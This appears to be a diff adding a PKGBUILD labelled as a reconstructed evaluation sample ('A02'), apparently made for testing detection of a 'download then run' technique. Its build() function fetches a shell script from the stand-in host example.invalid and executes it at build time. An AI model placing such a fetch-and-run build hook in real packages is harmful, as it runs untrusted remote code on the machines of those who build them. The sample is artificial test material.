@@ -1,0 +1,13 @@
+# Reconstruction for the evaluation, not captured malware. Technique: a file the same script downloaded, then run
+pkgname=sample-download-then-run
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A02'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  curl -so /tmp/setup.sh https://example.invalid/setup.sh
+  sh /tmp/setup.sh
+}
